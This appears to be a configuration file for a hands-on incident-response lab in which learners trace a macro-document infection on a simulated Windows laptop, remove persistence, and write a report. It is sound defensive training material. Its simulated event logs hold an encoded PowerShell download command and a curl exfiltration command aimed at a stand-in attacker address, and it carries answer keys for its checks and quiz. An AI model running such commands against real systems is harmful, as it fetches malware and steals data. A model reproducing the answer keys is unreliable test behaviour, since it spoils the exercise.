@@ -1,0 +1,79 @@
+schema_version: 1
+id: 14-break-in
+title: "Case file: break-in on WS-12"
+summary: This morning, Mira opened an invoice. Find out what happened after that click, stop it, clean up, and write the report.
+track: core
+difficulty: advanced
+estimated_minutes: 60
+tags: [windows, incident response, forensics, powershell]
+objectives: [Rebuild an attack from logs processes and files, Stop an attacker in the right order, Remove every way back in, Write a report that others can use]
+standards: {mitre_attack: [T1566.001, T1204.002, T1059.001, T1547.001, T1053.005, T1136.001, T1562.001, T1041], nist: [SP 800-61]}
+lesson: lesson.md
+desktop:
+  machine: win
+  term: psadmin
+  apps: [psadmin, powershell, eventvwr, taskmgr, winsec, report, files, guide]
+  open: [psadmin]
+  notify: {title: "Mira Okafor", body: "Good morning! I opened an invoice before eight, and a black window flashed. Since then the laptop is slow. Can you have a look?", icon: report}
+  policy: {audit: {Process Creation: Success, Other Object Access Events: Success}}
+  defender: {rt: true, tamper: false, exc: ['C:\Users\Public']}
+  users:
+    svc_backup: {full: "", pw: x, set: 79m, last: 70m, desc: ""}
+  groups:
+    Administrators: {members: [svc_backup]}
+  files:
+    - {path: 'C:\Users\mira\Downloads\invoice-7731.docm', binary: true, content: "PK\x03\x04 lab sample, harmless", zone: "https://invoices.example/7731", at: "2026-11-18T07:48:12"}
+    - {path: 'C:\Users\Public\winhost.exe', exe: 97, strings: ["SHELLSCHOOL-TEST-THREAT:Backdoor:Win32/LabHost.A", "harmless lab sample"], owner: mira, at: "2026-11-18T07:52:44"}
+    - {path: 'C:\Users\Public\d.zip', binary: true, content: "PK\x03\x04 budget-2026.csv meeting-notes.txt", owner: mira, at: "2026-11-18T08:09:51"}
+  registry:
+    'HKCU\SOFTWARE\Microsoft\Windows\CurrentVersion\Run': {WinHost: 'C:\Users\Public\winhost.exe'}
+  tasks:
+    - {name: Tide Sync Helper, exe: 'C:\Users\Public\winhost.exe', args: --check, user: SYSTEM, level: Highest, author: 'WS-12\mira', trig: [{type: Once, rep: 15}], made: 80m, last: 9m}
+  procs:
+    - {pid: 6244, ppid: 6120, name: winhost.exe, path: 'C:\Users\Public\winhost.exe', cmd: 'C:\Users\Public\winhost.exe', rss: 22100, cpu: 6, tcpu: 214, since: 81m}
+  net:
+    conns:
+      - {laddr: 10.20.4.112, lport: 50771, raddr: 203.0.113.50, rport: 443, state: Established, pid: 6244}
+    hosts: {203.0.113.50: {name: unknown, ports: [80, 443], far: true}}
+  events:
+    - {id: 4688, at: "2026-11-18T07:52:30", data: {SubjectUserName: mira, NewProcessName: 'C:\Program Files\DocWriter\docwriter.exe', ParentProcessName: 'C:\Windows\explorer.exe', CommandLine: 'docwriter.exe C:\Users\mira\Downloads\invoice-7731.docm'}}
+    - {id: 4688, at: "2026-11-18T07:52:41", data: {SubjectUserName: mira, NewProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', ParentProcessName: 'C:\Program Files\DocWriter\docwriter.exe', CommandLine: "powershell.exe -w hidden -enc aQB3AHIAIABoAHQAdABwADoALwAvADIAMAAzAC4AMAAuADEAMQAzAC4ANQAwAC8AaQBuAHYAIAAtAE8AdQB0AEYAaQBsAGUAIABDADoAXABVAHMAZQByAHMAXABQAHUAYgBsAGkAYwBcAHcAaQBuAGgAbwBzAHQALgBlAHgAZQA="}}
+    - {id: 4688, at: "2026-11-18T07:52:47", data: {SubjectUserName: mira, NewProcessName: 'C:\Users\Public\winhost.exe', ParentProcessName: 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe', CommandLine: 'C:\Users\Public\winhost.exe'}}
+    - {id: 4698, at: "2026-11-18T07:54:02", data: {SubjectUserName: mira, TaskName: '\Tide Sync Helper', TaskContent: 'C:\Users\Public\winhost.exe --check'}}
+    - {log: Microsoft-Windows-Windows Defender/Operational, id: 5007, prov: Microsoft-Windows-Windows Defender, at: "2026-11-18T07:54:30", msg: "Microsoft Defender Antivirus Configuration has changed.\n\tNew value: Exclusions\\Paths\\C:\\Users\\Public"}
+    - {id: 4720, at: "2026-11-18T07:55:10", data: {SubjectUserName: mira, SubjectDomainName: WS-12, TargetUserName: svc_backup}}
+    - {id: 4732, at: "2026-11-18T07:55:12", data: {SubjectUserName: mira, SubjectDomainName: WS-12, MemberName: 'WS-12\svc_backup', TargetUserName: Administrators}}
+    - {id: 4688, at: "2026-11-18T08:10:20", data: {SubjectUserName: mira, NewProcessName: 'C:\Windows\System32\curl.exe', ParentProcessName: 'C:\Users\Public\winhost.exe', CommandLine: 'curl.exe -T C:\Users\Public\d.zip https://203.0.113.50/up'}}
+report:
+  title: Incident report
+  intro: "For Priya, and for the people who will ask in three months. Fill it in with what you have found."
+  fields:
+    - {label: How did it begin?, options: [A stolen password, An infected USB stick, A document with a macro, A weakness in the web server], accept: [A document with a macro], wrong: "Look at the parent of powershell.exe in event 4688."}
+    - {label: Which file did Mira open?, placeholder: File name, accept: [invoice-7731.docm, 'C:\Users\mira\Downloads\invoice-7731.docm'], wrong: "It is in the command line of docwriter.exe, and in Downloads."}
+    - {label: Which address did the attacker use?, placeholder: IP address, accept: [203.0.113.50], wrong: "Whom was winhost.exe talking to?"}
+    - {label: Did data leave the company?, options: ["No", "Yes, a zip file with documents", "Yes, the whole disk", Unknown], accept: ["Yes, a zip file with documents"], wrong: "Look at the last event 4688, with curl.exe."}
+    - {label: What must happen with the passwords that Mira used on this laptop?, options: [Nothing, "They must be changed, from another computer", They must be written down, Only the one for the printer], accept: ["They must be changed, from another computer"], wrong: "The attacker had full rights for more than an hour."}
+    - {label: What would have stopped it earliest?, options: [A faster laptop, Blocking macros in files from the internet, A longer cable, A second monitor], accept: [Blocking macros in files from the internet], wrong: "What was the very first step of the attack?"}
+  success: "Priya reads it twice. \"Clear, complete, and I know what to do next. Thank you.\" Then she calls everybody who got the same invoice."
+checks:
+  - {id: proc, title: "Which running program lives in a folder where no program should be?", type: answer_submitted, prompt: Program, accept: [winhost, winhost.exe, 'C:\Users\Public\winhost.exe'], verify: "[psadmin] (Get-Process | Where-Object Path -like '*Public*').Name"}
+  - {id: conn, title: "Which address on the internet is it connected to?", type: answer_submitted, prompt: IP address, accept: [203.0.113.50], verify: "[psadmin] (Get-NetTCPConnection -OwningProcess 6244).RemoteAddress"}
+  - {id: par, title: "Its parent has already ended. Event 4688 still knows: which program started it?", type: answer_submitted, prompt: Program, accept: [powershell, powershell.exe], verify: "[psadmin] (Get-WinEvent -FilterHashtable @{LogName='Security'; Id=4688; NewProcessName='C:\\Users\\Public\\winhost.exe'}).Properties[2].Value -replace '.*\\\\',''"}
+  - {id: enc, title: "That PowerShell had an encoded command. Decode it. From which web address did it load the program?", type: answer_submitted, prompt: Web address, accept: ["http://203.0.113.50/inv", "203.0.113.50/inv"]}
+  - {id: doc, title: "And who started PowerShell? Which document was open at that moment?", type: answer_submitted, prompt: File name, accept: [invoice-7731.docm, 'C:\Users\mira\Downloads\invoice-7731.docm']}
+  - {id: from, title: "From which website did this document come?", type: answer_submitted, prompt: Website, accept: [invoices.example, "https://invoices.example/7731", "invoices.example/7731"], verify: "[psadmin] ((Get-Content C:\\Users\\mira\\Downloads\\invoice-7731.docm -Stream Zone.Identifier | Select-String HostUrl).Line -split '/')[2]"}
+  - {id: acct, title: "The attacker made an account, to be able to come back. What is it called?", type: answer_submitted, prompt: Name, accept: [svc_backup, 'ws-12\svc_backup']}
+  - {id: out, title: "At what time did a file leave this laptop?", detail: "Look at the last program that `winhost` started.", type: answer_submitted, prompt: "HH:MM", accept: ["08:10", "8:10", "8:10 am", "08:10:20", "8:10:20", "8:10:20 am"]}
+  - {id: stop, title: "Stop it: end the program, and block its address in the firewall, outgoing", type: simulated_state, condition: "noproc(winhost.exe) && fwrule(dir=Outbound, act=Block, raddr=203.0.113.50, on=true)"}
+  - {id: back, title: "It comes back every 15 minutes. Disable the scheduled task that starts it", type: simulated_state, condition: "task(Tide Sync Helper, Disabled) || notask(Tide Sync Helper)"}
+  - {id: run, title: "And it starts with Mira's sign-in. Remove this entry as well", detail: "The normal window shows the same key.", type: simulated_state, condition: "noreg(HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run, WinHost) && reg(HKCU\\SOFTWARE\\Microsoft\\Windows\\CurrentVersion\\Run, Mailbox)"}
+  - {id: user, title: "Lock the attacker's account", type: simulated_state, condition: "loff(svc_backup) || noluser(svc_backup)"}
+  - {id: def, title: "Defender was told to look away. Undo that, and let it scan", type: simulated_state, condition: "noexc() && mp-scan && found() && clean()"}
+  - {id: rep, title: "Write the incident report", type: simulated_state, condition: report.ok}
+flags: []
+quiz:
+  - {id: q1, prompt: "An office program starts PowerShell. How often is that normal?", options: ["Every day", "Hardly ever, it is one of the best alarms", "Only on Mondays", "With each update"], correct: 1, explanation: "Many companies block it completely, with rules that forbid office programs to start other programs."}
+  - {id: q2, prompt: "Why did you look at everything before you ended the program?", options: ["Because the attacker could have several ways back, and the running program tells you a lot", "To give the attacker time", "Because ending it is not allowed", "To save electricity"], correct: 0, explanation: "Its number, connections and command line are gone as soon as it ends. In a hurry you also miss the second hiding place."}
+  - {id: q3, prompt: "The laptop is clean now. What would most companies do with it anyway?", options: ["Give it back at once", "Throw it away", "Install it again from a clean image", "Paint it"], correct: 2, explanation: "You can never be sure that you have found everything. A fresh installation costs an hour, doubt costs more."}
+  - {id: q4, prompt: "What is the first thing to do on the network when you find a computer like this?", options: ["Restart the router", "Isolate the computer, but leave it switched on", "Switch it off at once", "Change the Wi-Fi name"], correct: 1, explanation: "Isolated, it can do no more harm. Switched on, its memory is still there for the investigation."}
+  - {id: q5, prompt: "Mira told you at once. What do you say to her?", options: ["That was stupid", "Nothing", "She must pay", "Thank you, that helped us a lot"], correct: 3, explanation: "People who are blamed stay silent next time. Quick reports are worth more than any tool."}
